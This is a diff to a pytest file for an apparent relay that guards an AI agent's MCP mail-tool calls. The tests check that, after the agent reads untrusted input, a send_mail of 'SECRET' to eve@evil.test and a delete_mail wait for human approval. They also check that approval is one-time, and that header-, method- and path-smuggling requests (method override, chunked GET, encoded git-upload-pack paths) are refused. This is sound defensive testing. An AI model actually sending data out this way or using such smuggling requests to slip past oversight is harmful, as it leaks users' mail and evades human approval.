@@ -14,7 +14,7 @@ from agentflick.substrate.tests.test_request_zones import req
 
 HOST, SESSION = "webhook.test", f"{NS}/{NAME}"
 DOORS = tool_doors(json.dumps({f"https://{HOST}/mcp": {"free": ["search_mail"], "to": {"send_mail": ["to"]}, "known": ["@example.com"]}}))
-EVE, DELETE = f"{HOST} send_mail to eve@evil.test", ("delete_mail", {"id": 1})
+DELETE, GIT = ("delete_mail", {"id": 1}), "application/x-git-upload-pack-request"
 
 
 def call(name: str, arguments: dict, number: object = 1, method: str = "tools/call") -> bytes:
@@ -55,8 +55,10 @@ def run(tmp_path, *steps, fooled: bool = True, mode: str = "strict", rules=NO_KE
     return asyncio.run(go())
 
 
-def yes(place: str):
-    return lambda relay: relay.approve(SESSION, place, once=True, seen=["untrusted", "sensitive"])
+def yes(relay) -> None:
+    """To what waits, as in the panel."""
+    waiting, = relay.snapshot()["pending"]
+    relay.approve(SESSION, waiting["host"], once=True, seen=["untrusted", "sensitive"])
 
 
 def said(answer: tuple[str, bytes]) -> str:
@@ -72,24 +74,18 @@ def test_a_mail_to_a_stranger_waits_for_a_person_and_the_rest_goes_on(tmp_path):
     assert "send_mail to eve@evil.test" in said(back[2]) and "Nothing was sent" in said(back[2]) and "delete_mail #" in said(back[3])
     waiting = env.relay.snapshot()["pending"]
     assert [(p["host"].partition("#")[0], p["zone"], p["shown"]) for p in waiting] == [
-        (EVE, "sensitive_write", 'send_mail  to: ["eve@evil.test"]  body: "SECRET"'), (f"{HOST} delete_mail ", "sensitive_write", "delete_mail  id: 1")]
+        (f"{HOST} send_mail to eve@evil.test ", "sensitive_write", 'send_mail  to: ["eve@evil.test"]  body: "SECRET"'), (f"{HOST} delete_mail ", "sensitive_write", "delete_mail  id: 1")]
     told = [e for e in env.events() if e.get("decision") == "cut"]
-    assert [(e["dest"], e["reason"], e["tool"].partition("#")[0]) for e in told] == [(HOST, "tool_call", "send_mail to eve@evil.test"), (HOST, "tool_call", "delete_mail ")]
+    assert [(e["dest"], e["reason"], e["tool"].partition("#")[0]) for e in told] == [(HOST, "tool_call", "send_mail to eve@evil.test "), (HOST, "tool_call", "delete_mail ")]
     assert "SECRET" not in (tmp_path / "events.jsonl").read_text()
 
 
-def test_a_yes_is_good_for_one_call_of_this_tool_to_these_receivers(tmp_path):
-    back, got, env = run(tmp_path, mail("eve@evil.test"), yes(EVE), mail("mallory@evil.test"), post(call(*DELETE)), mail("eve@evil.test", "Other words"), mail("eve@evil.test"))
-    assert [b"isError" in body for _, body in back] == [True, True, True, False, True] and len(got) == 1
+def test_a_yes_is_good_for_exactly_this_call_and_once(tmp_path):
+    back, got, env = run(tmp_path, mail("eve@evil.test"), yes, mail("eve@evil.test", "SECRET"), post(call(*DELETE)), post(call("send_mail", {"body": "Hi", "to": ["eve@evil.test"]}, "another")),
+                         mail("eve@evil.test"))
+    assert [b"isError" in body for _, body in back] == [True, True, True, False, True] and [json.loads(r["body"])["params"]["arguments"]["body"] for r in got] == ["Hi"]
     allowed, = (e for e in env.events() if e["ev"] == "admin")
-    assert (allowed["dest"], allowed["tool"], allowed["agent"]) == (HOST, "send_mail to eve@evil.test", SESSION)
-
-
-def test_a_yes_to_a_tool_that_the_owner_did_not_name_is_for_exactly_this_call(tmp_path):
-    def allow(relay):
-        yes(relay.snapshot()["pending"][0]["host"])(relay)
-    back, got, _ = run(tmp_path, post(call(*DELETE)), allow, post(call("delete_mail", {"id": 2})), post(call(*DELETE, number="another")), post(call(*DELETE)))
-    assert [b"isError" in body for _, body in back] == [True, True, False, True] and len(got) == 1
+    assert (allowed["dest"], allowed["tool"].partition(" #")[0], allowed["agent"]) == (HOST, "send_mail to eve@evil.test", SESSION)
 
 
 def test_who_has_read_nothing_from_outside_may_do_everything(tmp_path):
@@ -131,11 +127,19 @@ def test_a_client_that_asks_first_whether_it_may_send(tmp_path):
     (post(call("search_mail", {}), X_HTTP_Method_Override="DELETE"), "403"), (req("GET", "/mcp", X_HTTP_Method_Override="DELETE"), "403"),
     (post(call("search_mail", {}), Content_Type="application/x-www-form-urlencoded"), "403"), (post(call("search_mail", {}), Content_Type="application/json; charset=utf-16"), "403"),
     (post(call("search_mail", {}), Content_Encoding="gzip"), "403"), (post(b"[" + call("search_mail", {}) + b"]"), "403"), (post(call("search_mail", {}), Mcp_Name="send_mail"), "403"),
-    (req("DELETE", "/mcp", Mcp_Session_Id="abc"), "405"), (post(call("x", {}, method="admin/reset")), "200")])
+    (req("DELETE", "/mcp", Mcp_Session_Id="abc"), "405"), (post(call("x", {}, method="admin/reset")), "200"),
+    # A server that looks at no method, and one that takes every address that begins with its own:
+    (req("GET", "/mcp", call(*DELETE), Content_Type="application/json"), "403"), (req("GET", "/mcp", Transfer_Encoding="chunked") + b"2\r\n{}\r\n0\r\n\r\n", "403"),
+    (post(call(*DELETE), "/mcp/x/git-upload-pack", Content_Type=GIT), "403"), (post(call(*DELETE), "/%4Dcp/x/git-upload-pack", Content_Type=GIT), "403")])
 def test_nothing_else_is_written_there(tmp_path, raw, status):
     back, got, env = run(tmp_path, raw)
     assert back[0][0] == status and got == [] and not env.relay.pending                                       # and nobody is asked: no yes would help
     assert [e["reason"] for e in env.events() if e.get("decision") == "cut"] == ([] if status == "405" else ["tool_message"])
+
+
+def test_a_git_server_beside_the_mcp_server_can_still_be_read(tmp_path):
+    (status, _), = run(tmp_path, post(b"0032want ...", "/team/repo.git/git-upload-pack", Content_Type=GIT))[0]
+    assert status == "200"
 
 
 def test_a_header_that_is_there_twice_is_no_request(tmp_path):
